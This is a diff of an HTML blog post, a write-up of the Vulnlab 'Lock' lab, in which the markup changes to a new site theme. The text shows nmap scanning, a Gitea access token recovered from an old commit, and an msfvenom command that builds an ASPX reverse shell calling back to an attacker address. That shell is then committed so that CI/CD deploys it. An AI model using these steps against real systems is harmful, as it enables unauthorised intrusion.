@@ -1,12 +1,12 @@
 <!DOCTYPE html>
-<html lang="en" data-appearance="auto" data-view="list">
+<html lang="en" data-appearance="auto">
 
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
   <title>Lock - Vulnlab · serioton</title>
   <meta name="color-scheme" content="light dark">
-  <meta name="theme-color" content="#f4f6fa">
+  <meta name="theme-color" content="#fafafa">
   <link rel="canonical" href="https://seriotonctf.github.io/Lock-Vulnlab/">
   <meta name="google-site-verification" content="LRXlb96eJZdorgjhDUO6FwmpjXL9noPqs730qA_anbg">
   
@@ -41,27 +41,22 @@
     (function () {
       var d = document.documentElement, s = null;
       d.classList.add('js');
-      try { s = localStorage.getItem('morpho-appearance'); } catch (e) {}
+      try { s = localStorage.getItem('sumi-appearance') || localStorage.getItem('morpho-appearance'); } catch (e) {}
       var a = s || d.getAttribute('data-appearance');
       var dark = a === 'dark' || (a === 'auto' && matchMedia('(prefers-color-scheme: dark)').matches);
-      var v = null;
-      
       d.setAttribute('data-appearance', a);
       d.setAttribute('data-theme', dark ? 'dark' : 'light');
-      if (dark) document.querySelector('meta[name="theme-color"]').content = '#0a0e18';
-      
+      if (dark) document.querySelector('meta[name="theme-color"]').content = '#151617';
     })();
   </script>
-  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/bricolage-grotesque-latin.woff2">
   <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/ibm-plex-sans-latin.woff2">
+  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/jetbrains-mono-latin.woff2">
   
-<link rel="stylesheet" href="/css/morpho.css">
+<link rel="stylesheet" href="/css/sumi.css">
 
   <style>
-    :root { --accent: #2547d0; }
-    [data-theme="dark"] { --accent: #7d95ff; }
     
-    :root { --font-prose: "IBM Plex Sans", ui-sans-serif, system-ui, -apple-system, "Segoe UI", sans-serif; }
+    
     @view-transition { navigation: auto; }
   </style>
   <link rel="apple-touch-icon" href="/img/cat-icon-touch.png">
@@ -70,45 +65,25 @@
 
 
 
+  <script type="speculationrules">{"prefetch":[{"where":{"and":[{"href_matches":"/*"},{"not":{"href_matches":"/*.*"}}]},"eagerness":"moderate"}]}</script>
 <meta name="generator" content="Hexo 6.3.0"><script defer src="https://cloud.umami.is/script.js" data-website-id="d3055fdb-ca5d-4cda-9e97-594c34c16316" data-domains="seriotonctf.github.io"></script></head>
 
-<body class="is-post body-plex">
+<body class="is-post">
   <a class="skip-link" href="#main">Skip to content</a>
   <header class="site-header" data-header>
-  <div class="header-inner">
+  <div class="wrap header-inner">
     <a class="brand" href="/" aria-label="serioton">
       
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-h" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-h)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
       <span class="brand-name">serioton</span>
     </a>
     <nav class="site-nav" aria-label="Primary" data-nav>
       <ul>
         
-          <li><a href="/">Home</a></li>
+          <li><a href="/">Posts</a></li>
         
           <li><a href="/categories/cheatsheet/">Cheatsheets</a></li>
         
-          <li><a href="/archives/">Archives</a></li>
-        
           <li><a href="/tags/">Tags</a></li>
-        
-          <li><a href="/categories/">Categories</a></li>
         
           <li><a href="/about/">About</a></li>
         
@@ -116,10 +91,8 @@
     </nav>
     <div class="header-actions">
       
-      <button class="search-trigger" type="button" data-search-open>
+      <button class="icon-btn" type="button" data-search-open aria-keyshortcuts="/" aria-label="Search" title="Search ( / )">
         <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m21 21-4.34-4.34" /><circle cx="11" cy="11" r="8" /></svg>
-        <span class="search-trigger-label">Search</span>
-        <kbd class="search-trigger-kbd" data-mod-key aria-hidden="true">Ctrl K</kbd>
       </button>
       
       <button class="icon-btn appearance-btn" type="button" data-appearance-toggle
@@ -134,95 +107,266 @@
       </button>
     </div>
   </div>
-  <div class="read-progress" data-progress aria-hidden="true"></div>
 </header>
 
   <main id="main" class="main" tabindex="-1">
     
-    
-<article class="post" style="--h: 244">
+<article class="wrap post has-toc">
   <header class="post-head">
-    <div class="post-wash" aria-hidden="true"></div>
-    <div class="wrap post-head-inner">
-      
-        <nav class="crumbs" aria-label="Category">
-          <a style="--cat-l:#2f5bd3;--cat-d:#8aa8ff" href="/categories/writeups/">writeups</a>
-        </nav>
-      
-      <h1 class="post-title">Lock - Vulnlab</h1>
-      
-      
+    <h1>Lock - Vulnlab</h1>
+    
 <ul class="post-meta">
+  <li><a href="/categories/writeups/">Writeups</a></li>
   <li><time datetime="2024-01-20T18:44:31.000Z">Jan 20, 2024</time></li>
-  <li class="meta-updated">Updated <time datetime="2025-08-25T11:49:10.000Z">Aug 25, 2025</time></li>
+  <li>Updated <time datetime="2025-08-25T11:49:10.000Z">Aug 25, 2025</time></li>
   <li>3 min read</li>
-  <li class="meta-words">643 words</li>
 </ul>
 
-      
-    </div>
+    
+    
   </header>
 
-  <div class="wrap post-grid">
-    <div class="post-main">
-      <div class="prose" data-prose
-           data-copy="Copy" data-copied="Copied"
-           data-expand="Show all {n} lines" data-collapse="Collapse"
-           data-fold="30"
-           data-code-copy="1"
-           data-lightbox="1">
-        <p>Lock is an easy windows box from Vulnlab created by xct and kozmer. It involves gaining a foothold by abusing CI&#x2F;CD in Gitea to upload a shell, decrypting mRemoteNG configs, and gaining system access by exploiting the MSI installer in PDF24 Creator.</p>
+  <div class="post-main">
+    <div class="prose" data-prose
+         data-copied="Copied" data-collapse="Collapse"
+         data-lightbox="1">
+      <p>Lock is an easy windows box from Vulnlab created by xct and kozmer. It involves gaining a foothold by abusing CI&#x2F;CD in Gitea to upload a shell, decrypting mRemoteNG configs, and gaining system access by exploiting the MSI installer in PDF24 Creator.</p>
 <h2 id="NMAP"><a href="#NMAP" class="headerlink" title="NMAP"></a>NMAP</h2><p>As always, we start with a standard nmap scan</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">PORT     STATE SERVICE</span><br><span class="line">80/tcp   open  http</span><br><span class="line">445/tcp  open  microsoft-ds</span><br><span class="line">3000/tcp open  ppp</span><br><span class="line">3389/tcp open  ms-wbt-server</span><br><span class="line">5357/tcp open  wsdapi</span><br></pre></td></tr></table></div></figure>
-<figure class="highlight plaintext is-terminal is-folded" style="--fold-lines:30"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>sudo nmap -sCV -p80,445,3000,3389,5357 --min-rate=5000 10.10.78.126 | tee nmap.txt</span><br><span class="line is-out">[sudo] password for serioton:</span><br><span class="line is-out">Starting Nmap 7.94SVN ( &lt;https://nmap.org&gt; ) at 2024-01-19 08:18 EST</span><br><span class="line is-out">Nmap scan report for lock.vl (10.10.78.126)</span><br><span class="line is-out">Host is up (0.049s latency).</span><br><span class="line is-out"></span><br><span class="line is-out">PORT     STATE SERVICE       VERSION</span><br><span class="line is-out">80/tcp   open  http          Microsoft IIS httpd 10.0</span><br><span class="line is-out">|_http-title: Lock - Index</span><br><span class="line is-out">|_http-server-header: Microsoft-IIS/10.0</span><br><span class="line is-out">| http-methods:</span><br><span class="line is-out">|_  Potentially risky methods: TRACE</span><br><span class="line is-out">445/tcp  open  microsoft-ds?</span><br><span class="line is-out">3000/tcp open  ppp?</span><br><span class="line is-out">| fingerprint-strings:</span><br><span class="line is-out">|   GenericLines, Help, RTSPRequest:</span><br><span class="line is-out">|     HTTP/1.1 400 Bad Request</span><br><span class="line is-out">|     Content-Type: text/plain; charset=utf-8</span><br><span class="line is-out">|     Connection: close</span><br><span class="line is-out">|     Request</span><br><span class="line is-out">|   GetRequest:</span><br><span class="line is-out">|     HTTP/1.0 200 OK</span><br><span class="line is-out">|     Cache-Control: max-age=0, private, must-revalidate, no-transform</span><br><span class="line is-out">|     Content-Type: text/html; charset=utf-8</span><br><span class="line is-out">....</span><br><span class="line is-out">HttpOnly; SameSite=Lax</span><br><span class="line is-out">|     X-Frame-Options: SAMEORIGIN</span><br><span class="line is-out">|     Date: Fri, 19 Jan 2024 13:18:29 GMT</span><br><span class="line is-out">|     &lt;!DOCTYPE html&gt;</span><br><span class="line is-out">|     &lt;html lang=&quot;en-US&quot; class=&quot;theme-auto&quot;&gt;</span><br><span class="line is-out">|     &lt;head&gt;</span><br><span class="line is-out">|     &lt;meta name=&quot;viewport&quot; content=&quot;width=device-width, initial-scale=1&quot;&gt;</span><br><span class="line is-out">|     &lt;title&gt;Gitea: Git with a cup of tea&lt;/title&gt;</span><br><span class="line is-out">....</span><br><span class="line is-out">|   HTTPOptions:</span><br><span class="line is-out">|     HTTP/1.0 405 Method Not Allowed</span><br><span class="line is-out">|     Allow: HEAD</span><br><span class="line is-out">|     Allow: GET</span><br><span class="line is-out">|     Cache-Control: max-age=0, private, must-revalidate, no-transform</span><br><span class="line is-out">|     Set-Cookie: i_like_gitea=8754cc9f87bf5b93; Path=/; HttpOnly; SameSite=Lax</span><br><span class="line is-out">|     Set-Cookie: _csrf=JMeupsqJURAdLO4SvVNoOVySlMM6MTcwNTY3MDMxNTA1NTIzMjMwMA; Path=/; Max-Age=86400; HttpOnly; SameSite=Lax</span><br><span class="line is-out">|     X-Frame-Options: SAMEORIGIN</span><br><span class="line is-out">|     Date: Fri, 19 Jan 2024 13:18:35 GMT</span><br><span class="line is-out">|_    Content-Length: 0</span><br><span class="line is-out">3389/tcp open  ms-wbt-server Microsoft Terminal Services</span><br><span class="line is-out">| rdp-ntlm-info:</span><br><span class="line is-out">|   Target_Name: LOCK</span><br><span class="line is-out">|   NetBIOS_Domain_Name: LOCK</span><br><span class="line is-out">|   NetBIOS_Computer_Name: LOCK</span><br><span class="line is-out">|   DNS_Domain_Name: Lock</span><br><span class="line is-out">|   DNS_Computer_Name: Lock</span><br><span class="line is-out">|   Product_Version: 10.0.20348</span><br><span class="line is-out">|_  System_Time: 2024-01-19T13:19:53+00:00</span><br><span class="line is-out">| ssl-cert: Subject: commonName=Lock</span><br><span class="line is-out">| Not valid before: 2023-12-27T14:19:36</span><br><span class="line is-out">|_Not valid after:  2024-06-27T14:19:36</span><br><span class="line is-out">|_ssl-date: 2024-01-19T13:20:32+00:00; -2s from scanner time.</span><br><span class="line is-out">5357/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)</span><br><span class="line is-out">|_http-title: Service Unavailable</span><br><span class="line is-out">|_http-server-header: Microsoft-HTTPAPI/2.0</span><br><span class="line is-out">...</span><br></pre></td></tr></table></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 61 lines">Show all 61 lines</button></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>PORT     STATE SERVICE
+80/tcp   open  http
+445/tcp  open  microsoft-ds
+3000/tcp open  ppp
+3389/tcp open  ms-wbt-server
+5357/tcp open  wsdapi</pre></div></figure>
+<figure class="highlight plaintext is-terminal is-folded" style="--fold-lines:30"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>sudo nmap -sCV -p80,445,3000,3389,5357 --min-rate=5000 10.10.78.126 | tee nmap.txt</span>
+[sudo] password for serioton:
+Starting Nmap 7.94SVN ( &lt;https://nmap.org&gt; ) at 2024-01-19 08:18 EST
+Nmap scan report for lock.vl (10.10.78.126)
+Host is up (0.049s latency).
+
+PORT     STATE SERVICE       VERSION
+80/tcp   open  http          Microsoft IIS httpd 10.0
+|_http-title: Lock - Index
+|_http-server-header: Microsoft-IIS/10.0
+| http-methods:
+|_  Potentially risky methods: TRACE
+445/tcp  open  microsoft-ds?
+3000/tcp open  ppp?
+| fingerprint-strings:
+|   GenericLines, Help, RTSPRequest:
+|     HTTP/1.1 400 Bad Request
+|     Content-Type: text/plain; charset=utf-8
+|     Connection: close
+|     Request
+|   GetRequest:
+|     HTTP/1.0 200 OK
+|     Cache-Control: max-age=0, private, must-revalidate, no-transform
+|     Content-Type: text/html; charset=utf-8
+....
+HttpOnly; SameSite=Lax
+|     X-Frame-Options: SAMEORIGIN
+|     Date: Fri, 19 Jan 2024 13:18:29 GMT
+|     &lt;!DOCTYPE html&gt;
+|     &lt;html lang=&quot;en-US&quot; class=&quot;theme-auto&quot;&gt;
+|     &lt;head&gt;
+|     &lt;meta name=&quot;viewport&quot; content=&quot;width=device-width, initial-scale=1&quot;&gt;
+|     &lt;title&gt;Gitea: Git with a cup of tea&lt;/title&gt;
+....
+|   HTTPOptions:
+|     HTTP/1.0 405 Method Not Allowed
+|     Allow: HEAD
+|     Allow: GET
+|     Cache-Control: max-age=0, private, must-revalidate, no-transform
+|     Set-Cookie: i_like_gitea=8754cc9f87bf5b93; Path=/; HttpOnly; SameSite=Lax
+|     Set-Cookie: _csrf=JMeupsqJURAdLO4SvVNoOVySlMM6MTcwNTY3MDMxNTA1NTIzMjMwMA; Path=/; Max-Age=86400; HttpOnly; SameSite=Lax
+|     X-Frame-Options: SAMEORIGIN
+|     Date: Fri, 19 Jan 2024 13:18:35 GMT
+|_    Content-Length: 0
+3389/tcp open  ms-wbt-server Microsoft Terminal Services
+| rdp-ntlm-info:
+|   Target_Name: LOCK
+|   NetBIOS_Domain_Name: LOCK
+|   NetBIOS_Computer_Name: LOCK
+|   DNS_Domain_Name: Lock
+|   DNS_Computer_Name: Lock
+|   Product_Version: 10.0.20348
+|_  System_Time: 2024-01-19T13:19:53+00:00
+| ssl-cert: Subject: commonName=Lock
+| Not valid before: 2023-12-27T14:19:36
+|_Not valid after:  2024-06-27T14:19:36
+|_ssl-date: 2024-01-19T13:20:32+00:00; -2s from scanner time.
+5357/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-title: Service Unavailable
+|_http-server-header: Microsoft-HTTPAPI/2.0
+...</pre></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 61 lines">Show all 61 lines</button></div></figure>
 <p>From the Nmap scan, we can see there are 5 ports open.</p>
 <h2 id="WEB"><a href="#WEB" class="headerlink" title="WEB"></a>WEB</h2><p>We start by looking at the website on port 80, but there is nothing interesting so far.</p>
 <h2 id="GITEA"><a href="#GITEA" class="headerlink" title="GITEA"></a>GITEA</h2><p>We have Gitea running on port 3000, so let’s go there. There is an interesting script inside the <code class="nb">dev-scripts</code> repository of the <code class="nb">ellen.freeman</code> user<br><a target="_blank" rel="noopener" href="http://lock.vl:3000/ellen.freeman/dev-scripts/src/branch/main/repos.py">http://lock.vl:3000/ellen.freeman/dev-scripts/src/branch/main/repos.py</a> which looks like it’s using a gitea access token. If we go to the commits we can see the Gitea access token is there in the initial commit:</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">...</span><br><span class="line"># store this in env instead at some point</span><br><span class="line">PERSONAL_ACCESS_TOKEN = &#x27;&lt;REDACTED&gt;&#x27;</span><br><span class="line">...</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>...
+# store this in env instead at some point
+PERSONAL_ACCESS_TOKEN = &#x27;&lt;REDACTED&gt;&#x27;
+...</pre></div></figure>
 <p>Great, now we have the access token. What we can do with it? We can place it inside the script we just got and run it like this:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>python3 repos.py &lt;http://lock.vl:3000&gt;</span><br><span class="line is-out">Repositories:</span><br><span class="line is-out">- ellen.freeman/dev-scripts</span><br><span class="line is-out">- ellen.freeman/website</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>python3 repos.py &lt;http://lock.vl:3000&gt;</span>
+Repositories:
+- ellen.freeman/dev-scripts
+- ellen.freeman/website</pre></div></figure>
 <p>As you can see, there is another repo called “website”, so let’s clone it:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>git config --global http.extraHeader &quot;Authorization: token &lt;REDACTED&gt;&quot;</span><br><span class="line is-cmd"><span class="m-prompt">➜  </span>git clone http://lock.vl:3000/ellen.freeman/website</span><br><span class="line is-out">Cloning into &#x27;website&#x27;...</span><br><span class="line is-out">remote: Enumerating objects: 165, done.</span><br><span class="line is-out">remote: Counting objects: 100% (165/165), done.</span><br><span class="line is-out">remote: Compressing objects: 100% (128/128), done.</span><br><span class="line is-out">remote: Total 165 (delta 35), reused 153 (delta 31), pack-reused 0</span><br><span class="line is-out">Receiving objects: 100% (165/165), 7.16 MiB | 1.78 MiB/s, done.</span><br><span class="line is-out">Resolving deltas: 100% (35/35), done.</span><br></pre></td></tr></table></div></figure>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cd website</span><br><span class="line is-cmd"><span class="m-prompt">➜  </span>ls</span><br><span class="line is-out">assets  changelog.txt  index.html  readme.md</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>git config --global http.extraHeader &quot;Authorization: token &lt;REDACTED&gt;&quot;</span>
+<span class="is-cmd"><span class="m-prompt">$ </span>git clone http://lock.vl:3000/ellen.freeman/website</span>
+Cloning into &#x27;website&#x27;...
+remote: Enumerating objects: 165, done.
+remote: Counting objects: 100% (165/165), done.
+remote: Compressing objects: 100% (128/128), done.
+remote: Total 165 (delta 35), reused 153 (delta 31), pack-reused 0
+Receiving objects: 100% (165/165), 7.16 MiB | 1.78 MiB/s, done.
+Resolving deltas: 100% (35/35), done.</pre></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>cd website</span>
+<span class="is-cmd"><span class="m-prompt">$ </span>ls</span>
+assets  changelog.txt  index.html  readme.md</pre></div></figure>
 <p>This looks like it’s the website running on port 80. The <code class="nb">README.md</code> file mentions something interesting</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cat readme.md</span><br><span class="line is-out"># New Project Website</span><br><span class="line is-out"></span><br><span class="line is-out">CI/CD integration is now active - changes to the repository will automatically be deployed to the webserver</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>cat readme.md</span>
+# New Project Website
+
+CI/CD integration is now active - changes to the repository will automatically be deployed to the webserver</pre></div></figure>
 <h2 id="Shell-as-ellen-freeman"><a href="#Shell-as-ellen-freeman" class="headerlink" title="Shell as ellen.freeman"></a>Shell as ellen.freeman</h2><p>The README file suggests that any changes made to the repository, such as adding or modifying files, will automatically be deployed to the associated web server. So the idea here to commit an aspx shell, which the CI&#x2F;CD pipeline will then automatically deploy to the web server. Once deployed, we can get a shell by accessing <code>http://lock.vl/shell.aspx</code>.<br>Let’s execute the attack. First, we need to generate an aspx shell using msfvenom like this:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.8.0.210 LPORT=443 -f aspx -o exploit.aspx</span><br><span class="line is-out">[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload</span><br><span class="line is-out">[-] No arch selected, selecting arch: x64 from the payload</span><br><span class="line is-out">No encoder specified, outputting raw payload</span><br><span class="line is-out">Payload size: 460 bytes</span><br><span class="line is-out">Final size of aspx file: 3402 bytes</span><br><span class="line is-out">Saved as: exploit.aspx</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.8.0.210 LPORT=443 -f aspx -o exploit.aspx</span>
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+[-] No arch selected, selecting arch: x64 from the payload
+No encoder specified, outputting raw payload
+Payload size: 460 bytes
+Final size of aspx file: 3402 bytes
+Saved as: exploit.aspx</pre></div></figure>
 <p>After that, we need to add the <code class="nb">exploit.aspx</code> file to our Git staging area and commit the changes:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>git add exploit.aspx</span><br><span class="line is-cmd"><span class="m-prompt">➜  </span>git commit -m &quot;meow&quot;</span><br><span class="line is-out">[main d182b50] meow</span><br><span class="line is-out"> 1 file changed, 45 insertions(+)</span><br><span class="line is-out"> create mode 100644 exploit.aspx</span><br></pre></td></tr></table></div></figure>
